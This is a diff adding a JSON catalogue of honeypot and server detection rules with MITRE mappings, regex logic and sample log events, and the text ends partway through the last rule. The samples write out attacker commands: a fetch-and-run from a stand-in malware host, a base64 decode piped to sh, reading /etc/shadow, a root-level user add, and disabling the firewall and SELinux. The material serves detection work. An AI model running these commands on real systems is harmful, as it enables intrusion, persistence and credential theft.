@@ -1,0 +1,725 @@
+{
+ "schema": 1,
+ "generated": 1798475549,
+ "wazuh": null,
+ "summary": {
+  "rules": 39,
+  "tests": 197,
+  "techniques": 30
+ },
+ "last_run": {
+  "t": 1798475549,
+  "live": false,
+  "passed": 197,
+  "failed": 0,
+  "drift": 0
+ },
+ "rules": [
+  {
+   "id": "8fcd426b-e3b1-41d4-8ffe-435053fa398c",
+   "title": "Honeypot: command on the fake Android device",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A client sent a shell command to the Android Debug Bridge honeypot. Botnets look for phones and TV boxes with an open ADB port.",
+   "blind": "ADB on another port than 5555.",
+   "techniques": [
+    "T1059.004"
+   ],
+   "logic": "selection:\n  event.dataset: tpot.adbhoney\n  event.action: adbhoney.command.input\ncondition: selection",
+   "sample": "{\"eventid\":\"adbhoney.command.input\",\"input\":\"getprop ro.product.model\",\"src_ip\":\"203.0.113.11\",\"session\":\"0a0b0c\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\",\"unixtime\":1798427655,\"sensor\":\"adbhoney\"}",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "518f80b8-ab84-46fb-a470-5c8da4149dab",
+   "title": "Honeypot shell: login accepted",
+   "level": "low",
+   "source": "honeypot",
+   "what": "Cowrie accepted a login on the fake SSH or Telnet server. Cowrie does this by design: it lets a bot in after some tries.",
+   "blind": "The event does not tell a bot from a person.",
+   "techniques": [
+    "T1078"
+   ],
+   "logic": "selection:\n  event.dataset: tpot.cowrie\n  event.action: cowrie.login.success\ncondition: selection",
+   "sample": "{\"eventid\":\"cowrie.login.success\",\"username\":\"root\",\"password\":\"example-pass\",\"message\":\"login attempt [root/example-pass] succeeded\",\"protocol\":\"ssh\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 1,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "2de8628a-b0d7-48f7-abde-4fbb3303799e",
+   "title": "Honeypot: SMB connection to Dionaea",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A client connected to the fake Windows file share of Dionaea. Scanners and SMB worms such as WannaCry use this port. A connection alone does not show an exploit.",
+   "blind": "The JSON log of Dionaea has no file hash, so the rule cannot say that a file came with it. The rule \"New malware sample on the honeypot\" does that.",
+   "techniques": [
+    "T1595"
+   ],
+   "logic": "selection:\n  event.dataset: tpot.dionaea\n  event.action: connection-accept\n  network.protocol: smbd\ncondition: selection",
+   "sample": "{\"connection\":{\"protocol\":\"smbd\",\"transport\":\"tcp\",\"type\":\"accept\"},\"dst_ip\":\"::ffff:192.0.2.20\",\"dst_port\":445,\"src_hostname\":\"\",\"src_ip\":\"::ffff:203.0.113.11\",\"src_port\":40200,\"timestamp\":\"2026-12-28T03:14:15.926535\"}",
+   "tests": 1,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "63b35dc8-4bcb-441d-9a44-a0c61d508d9d",
+   "title": "Honeypot: contact with a fake industrial controller",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A client used an industrial protocol (Modbus, S7comm, BACnet, EtherNet/IP, IEC 104, Kamstrup, Guardian AST) with the Conpot honeypot.",
+   "blind": "The rule does not know a read from a write.",
+   "techniques": [
+    "T0883"
+   ],
+   "logic": "selection:\n  event.dataset: tpot.conpot\n  network.protocol:\n  - modbus\n  - s7comm\n  - bacnet\n  - enip\n  - iec104\n  - guardian_ast\n  - kamstrup_protocol\n  - kamstrup_management_protocol\ncondition: selection",
+   "sample": "{\"timestamp\":\"2026-12-28T03:14:15.926535\",\"sensorid\":\"conpot\",\"id\":\"0f7c1c1e-0000-4000-8000-000000000001\",\"src_ip\":\"203.0.113.11\",\"src_port\":40100,\"dst_ip\":\"192.0.2.20\",\"dst_port\":502,\"public_ip\":null,\"data_type\":\"modbus\",\"request\":null,\"response\":null,\"event_type\":null}",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "8836e1c9-1ef8-4231-ad1a-31840f50ddf1",
+   "title": "Honeypot shell: base64 text decoded",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A command in the fake shell decodes base64 text. Bots hide a script in base64 so that a simple text search does not find it.",
+   "blind": "Other encodings (xxd, openssl enc, printf with hex) and base64 in python or perl.",
+   "techniques": [
+    "T1140"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re: base64[^!-~]([^;&|(]*[^!-~])?(-[a-zA-Z]*[dD][a-zA-Z0-9]*|--d[a-z]*)([^-a-zA-Z0-9_.].*)?$\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"echo ZWNobyBoaQ== | base64 -d | sh\",\"message\":\"CMD: echo ZWNobyBoaQ== | base64 -d | sh\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 5,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "9525f113-85d9-4058-bb23-1edd5b37afa4",
+   "title": "Honeypot shell: service or boot script added",
+   "level": "medium",
+   "source": "honeypot",
+   "what": "A bot enabled a systemd unit, or wrote to /etc/systemd/system, /etc/init.d, /etc/rc.local or /etc/rcN.d in the fake shell. The malware then starts at each boot.",
+   "blind": "Units in the home folder of a user, and a service that a downloaded script adds.",
+   "techniques": [
+    "T1037.004",
+    "T1543.002"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - systemctl[^;&|]*.enable.\n  - ^(.*[^-a-zA-Z0-9_.])?(update-rc.d|chkconfig)[^-a-zA-Z0-9_.].+\n  - ([>]|tee.|cp.|mv.|ln.)[^;&|]*etc.(systemd.system|init[.]d|rc[.]local|rc[0-9][.]d)\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"systemctl daemon-reload; systemctl enable update.service\",\"message\":\"CMD: systemctl daemon-reload; systemctl enable update.service\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "dfcb873e-9b48-4e89-ba94-66905c0be4e4",
+   "title": "Honeypot shell: cron job added",
+   "level": "medium",
+   "source": "honeypot",
+   "what": "A bot added a cron job in the fake shell: a new crontab, or a file in /etc/cron.* or /var/spool/cron. Cron starts the malware again after a reboot.",
+   "blind": "An edit with sed -i, and a job that a downloaded script adds.",
+   "techniques": [
+    "T1053.003"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - ^(.*[^-a-zA-Z0-9_.])?crontab.-([^-a-zA-Z0-9].*)?$\n  - ^(.*[^-a-zA-Z0-9_.])?crontab.[^-;&|)>0-9]\n  - ([>]|tee.|cp.|mv.)[^;&|]*(etc.cron|spool.cron)\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"(crontab -l; echo \\\"*/5 * * * * /opt/x\\\") | crontab -\",\"message\":\"CMD: (crontab -l; echo \\\"*/5 * * * * /opt/x\\\") | crontab -\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "52db97bf-ac93-441a-9fe1-1abeda91a664",
+   "title": "Honeypot shell: download command",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A bot used wget, curl, tftp, ftpget or scp in the fake shell to get a file, usually the malware.",
+   "blind": "Downloads with python, perl, bash /dev/tcp or a renamed tool.",
+   "techniques": [
+    "T1105"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - ^(.*[^-a-zA-Z0-9_.])?(wget|curl|tftp|ftpget|scp)[^-a-zA-Z0-9_.].+\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"cd /opt; wget http://malware.example.com/sample.sh; sh sample.sh\",\"message\":\"CMD: cd /opt; wget http://malware.example.com/sample.sh; sh sample.sh\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "2fbc1d9f-3792-4a04-ad35-64b5ac14ddcc",
+   "title": "Honeypot shell: file from an attacker captured",
+   "level": "low",
+   "source": "honeypot",
+   "what": "Cowrie or ADBHoney stored a file that a bot downloaded or uploaded. The event has the SHA-256 hash and, for a download, the URL.",
+   "blind": "A file that a bot writes with echo, because it has no URL.",
+   "techniques": [
+    "T1105"
+   ],
+   "logic": "upload:\n  event.action:\n  - cowrie.session.file_upload\n  - adbhoney.session.file_upload\n  - adbhoney.session.file_download\ndownload:\n  event.action: cowrie.session.file_download\n  url.original|exists: true\ncondition: upload or download",
+   "sample": "{\"eventid\":\"cowrie.session.file_download\",\"url\":\"http://malware.example.com/sample.sh\",\"outfile\":\"dl/abababababababababababababababababababababababababababababababab\",\"shasum\":\"abababababababababababababababababababababababababababababababab\",\"destfile\":\"/tmp/sample.sh\",\"message\":\"Downloaded URL\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "40d63f5a-b581-44d9-a7d5-6819bb163d32",
+   "title": "Honeypot shell: firewall flushed or turned off",
+   "level": "medium",
+   "source": "honeypot",
+   "what": "A bot deleted all firewall rules or stopped the firewall in the fake shell (iptables, nftables, ufw, firewalld).",
+   "blind": "Rules that are deleted one at a time.",
+   "techniques": [
+    "T1686"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - ip6?tables[^;&|]*.(-F|-X|--flush|-P.[A-Z]+.ACCEPT)([^-a-zA-Z0-9_.].*)?$\n  - ufw.(--force.)?disable\n  - nft.flush\n  - systemctl[^;&|]*.(stop|disable|mask).[^;&|]*(firewalld|iptables|nftables|ufw)\n  - (service|init[.]d).(firewalld|iptables|nftables|ufw).stop\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"iptables -F; iptables -X\",\"message\":\"CMD: iptables -F; iptables -X\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "46b72428-c5e1-425a-9860-78adc6777f72",
+   "title": "Honeypot shell: hidden file in a temporary folder",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A command in the fake shell names a file or folder that starts with a dot in /tmp, /var/tmp, /dev/shm or /var/run. Bots keep their tools there.",
+   "blind": "A hidden file in a home folder, and a command that changes to the folder first.",
+   "techniques": [
+    "T1564.001"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|contains:\n  - /tmp/\n  - /dev/shm/\n  - /var/run/\n  process.command_line|re: '[^!-.0-~](tmp|dev[^!-.0-~]shm|var[^!-.0-~]run)[^!-.0-~]+[.][a-zA-Z0-9_]'\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"chmod +x /tmp/.sample\",\"message\":\"CMD: chmod +x /tmp/.sample\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "10886949-3d61-4244-8f81-0adce7beccc1",
+   "title": "Honeypot shell: command history cleared",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A bot cleared or turned off the shell history: history -c, HISTFILE, HISTSIZE=0, or a write to .bash_history.",
+   "blind": "Other shells, such as zsh.",
+   "techniques": [
+    "T1070.003"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - ^(.*[^-a-zA-Z0-9_.])?history.-[a-z]*c\n  - (HISTFILE|HISTSIZE=0|HISTFILESIZE=0)\n  - ^(.*[^-a-zA-Z0-9_.])?(rm|ln|shred|truncate).[^;&|]*[.]bash_history\n  - '[>][^;&|]*[.]bash_history'\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"history -c && exit\",\"message\":\"CMD: history -c && exit\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "08cd4e7b-0ad6-40c6-a8e2-4d17446fce62",
+   "title": "Honeypot shell: cryptocurrency miner",
+   "level": "medium",
+   "source": "honeypot",
+   "what": "A command in the fake shell names a miner program or a mining pool. The bot wants the CPU of the server to make coins.",
+   "blind": "A miner with a random file name.",
+   "techniques": [
+    "T1496.001"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\npool:\n  process.command_line|re: stratum[+](tcp|ssl|tls)\nminer:\n  process.command_line|re: (xmrig|xmr-stak|minerd|cpuminer|cryptonight|nanominer|kinsing|c3pool)\nstarted:\n  process.command_line|re:\n  - ^(.*[;&|(])?[^!-~]*((nohup|sudo|exec|setsid|then|do|sh|bash)[^!-~]+)*[-+.-:=@-Z_a-z~]*[.-0](xmrig|xmr-stak|minerd|cpuminer|cryptonight|nanominer|kinsing|c3pool)\n  - ^(.*[;&])?[^!-~]*((nohup|sudo|exec|setsid|then|do|sh|bash)[^!-~]+)*(xmrig|xmr-stak|minerd|cpuminer|cryptonight|nanominer|kinsing|c3pool)\nfilter_rival:\n  process.command_line|re: ^(.*[^-a-zA-Z0-9_.])?(grep|pgrep|pkill|killall|kill|ps).[^;&]*(xmrig|xmr-stak|minerd|cpuminer|cryptonight|nanominer|kinsing|c3pool)\ncondition: shell and (pool or started or (miner and not filter_rival))",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"./sshd -o stratum+tcp://pool.example.com:3333 -u wallet\",\"message\":\"CMD: ./sshd -o stratum+tcp://pool.example.com:3333 -u wallet\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 4,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "d9eec758-03ec-48cd-9fa3-63e7bdf10095",
+   "title": "Honeypot shell: new user account",
+   "level": "medium",
+   "source": "honeypot",
+   "what": "A bot made a user account in the fake shell with useradd or adduser, or wrote a line to /etc/passwd.",
+   "blind": "The newusers and usermod commands, and an edit of /etc/passwd with sed -i.",
+   "techniques": [
+    "T1136.001"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - ^(.*[^-a-zA-Z0-9_.])?(useradd|adduser)[^-a-zA-Z0-9_.].+\n  - '[>][^;&|]*etc.passwd'\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"/usr/sbin/useradd -o -u 0 -g 0 support\",\"message\":\"CMD: /usr/sbin/useradd -o -u 0 -g 0 support\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "e765d34e-fa63-41ac-ae6d-1430bfd9789e",
+   "title": "Honeypot shell: password changed",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A bot changed a password in the fake shell with chpasswd or passwd. The usual reason is to lock out other bots.",
+   "blind": "The usermod -p command and an edit of /etc/shadow.",
+   "techniques": [
+    "T1098"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - ^(.*[^-a-zA-Z0-9_.])?chpasswd([^-a-zA-Z0-9_.].*)?$\n  - ^(.*[;&|(].?)?(sudo.)?passwd([^-a-zA-Z0-9_.].*)?$\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"echo \\\"root:example-pass\\\"|chpasswd|bash\",\"message\":\"CMD: echo \\\"root:example-pass\\\"|chpasswd|bash\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "6ceb6c5d-d62c-4757-8d02-665950998bc5",
+   "title": "Honeypot shell: system information command",
+   "level": "informational",
+   "source": "honeypot",
+   "what": "A bot looked at the system: uname, nproc, lscpu, whoami, id, ps, free, /proc/cpuinfo and similar.",
+   "blind": "A script that reads the same data by itself.",
+   "techniques": [
+    "T1033",
+    "T1057",
+    "T1082"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - ^(.*[;&|(].?)?(sudo.)?([^;&|]*bin.[.]?.?)?(uname|nproc|lscpu|lsb_release|lspci|dmidecode|uptime|free|whoami|id|w|who|ps|top)([^-a-zA-Z0-9_.=].*)?$\n  - .(proc.(cpuinfo|meminfo|version|uptime)|etc.(os-release|issue))\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"ps aux | grep xmrig\",\"message\":\"CMD: ps aux | grep xmrig\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 5,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "29df0000-2aa7-4075-bd19-15db8a0de1af",
+   "title": "Honeypot shell: security tool stopped",
+   "level": "medium",
+   "source": "honeypot",
+   "what": "A bot tried to stop a protection tool in the fake shell: SELinux, AppArmor, auditd, fail2ban, the Wazuh agent, or the monitoring agent of a cloud provider.",
+   "blind": "A tool that is removed with the package manager.",
+   "techniques": [
+    "T1685"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - setenforce.0\n  - SELINUX=(disabled|permissive)\n  - systemctl[^;&|]*.(stop|disable|mask).[^;&|]*(auditd|apparmor|fail2ban|wazuh|falco|crowdsec|clamav|aegis|aliyun|cloudmonitor|rsyslog)\n  - ^(.*[^-a-zA-Z0-9_.])?(service|init[.]d).[^;&|]*(auditd|apparmor|fail2ban|wazuh|falco|crowdsec|clamav|aegis|aliyun|cloudmonitor|rsyslog).stop\n  - ^(.*[^-a-zA-Z0-9_.])?(kill|pkill|killall).[^;&|]*(auditd|apparmor|fail2ban|wazuh|falco|crowdsec|clamav|aegis|aliyun|cloudmonitor|rsyslog)\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"setenforce 0\",\"message\":\"CMD: setenforce 0\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 3,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "e6b78285-6d50-4946-957d-f960570300c4",
+   "title": "Honeypot shell: password hash file touched",
+   "level": "medium",
+   "source": "honeypot",
+   "what": "A command in the fake shell names /etc/shadow, the file with the password hashes. The usual reason is to copy the hashes and crack them on another computer.",
+   "blind": "A tool that opens the file by itself, such as unshadow in a script.",
+   "techniques": [
+    "T1003.008"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - etc.(shadow|gshadow)([^a-zA-Z0-9_].*)?$\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"cat /etc/shadow\",\"message\":\"CMD: cat /etc/shadow\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 1,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "e8d2b4a6-2458-439a-8eb5-e16ff684ccb1",
+   "title": "Honeypot shell: SSH key written to authorized_keys",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A bot wrote to an authorized_keys file in the fake shell. A key in that file gives SSH access without a password, and it stays after a password change.",
+   "blind": "An upload of the file with SFTP or SCP, and a path that is built from variables.",
+   "techniques": [
+    "T1098.004"
+   ],
+   "logic": "shell:\n  event.dataset:\n  - tpot.cowrie\n  - tpot.adbhoney\n  event.action|endswith: .command.input\ncommand:\n  process.command_line|re:\n  - '[>][^;&|]*authorized_keys'\n  - ^(.*[^-a-zA-Z0-9_.])?(tee|cp|mv|install)[^-a-zA-Z0-9_.][^;&|]*authorized_keys\ncondition: shell and command",
+   "sample": "{\"eventid\":\"cowrie.command.input\",\"input\":\"cd ~; mkdir -p .ssh; echo \\\"ssh-ed25519 AAAAexample test\\\" >> .ssh/authorized_keys\",\"message\":\"CMD: cd ~; mkdir -p .ssh; echo \\\"ssh-ed25519 AAAAexample test\\\" >> .ssh/authorized_keys\",\"src_ip\":\"203.0.113.10\",\"session\":\"a1b2c3d4e5f6\",\"sensor\":\"honeypot\",\"timestamp\":\"2026-12-28T03:14:15.926535Z\"}",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "8c8bd739-72c7-446e-a8c1-ee8d0faf6385",
+   "title": "Honeypot: Suricata alert with severity 1",
+   "level": "low",
+   "source": "honeypot",
+   "what": "The Suricata sensor on the honeypot made an alert with the highest severity (1). The signature name is in rule.name.",
+   "blind": "Traffic with TLS, and signatures with severity 2 or 3.",
+   "techniques": [
+    "T1595"
+   ],
+   "logic": "selection:\n  event.dataset: tpot.suricata\n  event.severity: 1\ncondition: selection",
+   "sample": "{\"timestamp\":\"2026-12-28T03:14:15.926535+0000\",\"flow_id\":123456789,\"in_iface\":\"eth0\",\"event_type\":\"alert\",\"src_ip\":\"203.0.113.11\",\"src_port\":40400,\"dest_ip\":\"192.0.2.20\",\"dest_port\":445,\"proto\":\"TCP\",\"app_proto\":\"smb\",\"alert\":{\"action\":\"allowed\",\"gid\":1,\"signature_id\":2000001,\"rev\":1,\"signature\":\"EXAMPLE exploit signature\",\"category\":\"Attempted Administrator Privilege Gain\",\"severity\":1,\"metadata\":{\"cve\":[\"CVE_2017_0144\"]}}}",
+   "tests": 1,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "c1a415be-7637-4362-bc76-d1a113f37b19",
+   "title": "Honeypot: exploit attempt on a web trap",
+   "level": "low",
+   "source": "honeypot",
+   "what": "A web trap says that a request is an exploit: Tanner (SQL injection, file inclusion, command injection), H0neytr4p (known CVEs), Log4Pot (Log4Shell) or CitrixHoneypot.",
+   "blind": "An exploit that the honeypot does not know, and the ASA honeypot, because its log is not JSON.",
+   "techniques": [
+    "T1190"
+   ],
+   "logic": "selection:\n  event.dataset:\n  - tpot.tanner\n  - tpot.h0neytr4p\n  - tpot.log4pot\n  - tpot.citrixhoneypot\n  event.action: exploit-attempt\ncondition: selection",
+   "sample": "{\"method\":\"GET\",\"path\":\"/index.php?page=../../etc/passwd\",\"headers\":{\"User-Agent\":\"example-agent/1.0\"},\"uuid\":\"0f7c1c1e-0000-4000-8000-000000000002\",\"peer\":{\"ip\":\"203.0.113.11\",\"port\":40300},\"status\":200,\"response_msg\":{\"version\":\"0.6.0\",\"response\":{\"message\":{\"detection\":{\"name\":\"lfi\",\"order\":2,\"type\":1},\"sess_uuid\":\"0f7c1c1e000040008000000000000003\"}}},\"timestamp\":\"2026-12-28T03:14:15.926535\"}",
+   "tests": 4,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "0ed751f7-aa84-4f29-b0df-0f4572ac02b9",
+   "title": "Server: SSH authorized_keys changed",
+   "level": "high",
+   "source": "servers",
+   "what": "An authorized_keys file is new or changed on a real server. A key in that file gives SSH access without a password.",
+   "blind": null,
+   "techniques": [
+    "T1098.004"
+   ],
+   "logic": "selection:\n  wazuh.integration.name: wazuh-fim\n  event.action:\n  - created\n  - modified\n  file.path|endswith:\n  - /.ssh/authorized_keys\n  - /.ssh/authorized_keys2\ncondition: selection",
+   "sample": "{\"collector\":\"file\",\"module\":\"fim\",\"data\":{\"event\":{\"created\":\"2026-12-28T03:14:15.000Z\",\"type\":\"modified\"},\"file\":{\"size\":120,\"permissions\":[\"rw-r--r--\"],\"uid\":\"0\",\"owner\":\"root\",\"gid\":\"0\",\"group\":\"root\",\"inode\":\"131090\",\"device\":\"2049\",\"mtime\":\"2026-12-28T03:14:14.000Z\",\"hash\":{\"md5\":\"d41d8cd98f00b204e9800998ecf8427e\",\"sha1\":\"da39a3ee5e6b4b0d3255bfef95601890afd80709\",\"sha256\":\"e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\"},\"path\":\"/root/.ssh/authorized_keys\",\"mode\":\"realtime\"}}}",
+   "tests": 2,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "af7d89dd-f4b3-43ca-9197-7354ebef0828",
+   "title": "Server: cron job changed",
+   "level": "medium",
+   "source": "servers",
+   "what": "A crontab, a file in /etc/cron.* or a user crontab is new or changed. Cron runs it as root or as the owner.",
+   "blind": null,
+   "techniques": [
+    "T1053.003"
+   ],
+   "logic": "source:\n  wazuh.integration.name: wazuh-fim\n  event.action:\n  - created\n  - modified\npath:\n- file.path:\n  - /etc/crontab\n  - /etc/anacrontab\n- file.path|startswith:\n  - /etc/cron.d/\n  - /etc/cron.hourly/\n  - /etc/cron.daily/\n  - /etc/cron.weekly/\n  - /etc/cron.monthly/\n  - /var/spool/cron/\nfilter_package:\n  file.path|endswith:\n  - .dpkg-new\n  - .dpkg-old\n  - .dpkg-dist\n  - .dpkg-tmp\n  - .rpmnew\n  - .rpmsave\nfilter_editor:\n  file.path|startswith: /var/spool/cron/crontabs/tmp.\nfilter_rpm:\n  file.path|re: '[;][0-9a-f]{8}$'\ncondition: source and path and not filter_package and not filter_rpm and not filter_editor",
+   "sample": "{\"collector\":\"file\",\"module\":\"fim\",\"data\":{\"event\":{\"created\":\"2026-12-28T03:14:15.000Z\",\"type\":\"added\"},\"file\":{\"size\":120,\"permissions\":[\"rw-r--r--\"],\"uid\":\"0\",\"owner\":\"root\",\"gid\":\"0\",\"group\":\"root\",\"inode\":\"131090\",\"device\":\"2049\",\"mtime\":\"2026-12-28T03:14:14.000Z\",\"hash\":{\"md5\":\"d41d8cd98f00b204e9800998ecf8427e\",\"sha1\":\"da39a3ee5e6b4b0d3255bfef95601890afd80709\",\"sha256\":\"e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\"},\"path\":\"/etc/cron.d/example\",\"mode\":\"realtime\"}}}",
+   "tests": 5,
+   "state": "offline",
+   "hits_24h": null,
+   "hits_30d": null,
+   "last_hit": null
+  },
+  {
+   "id": "269a83fd-5a6f-4125-aacc-802f5d890711",
+   "title": "New malware sample on the honeypot",
+   "level": "medium",
+   "source": "honeypot",
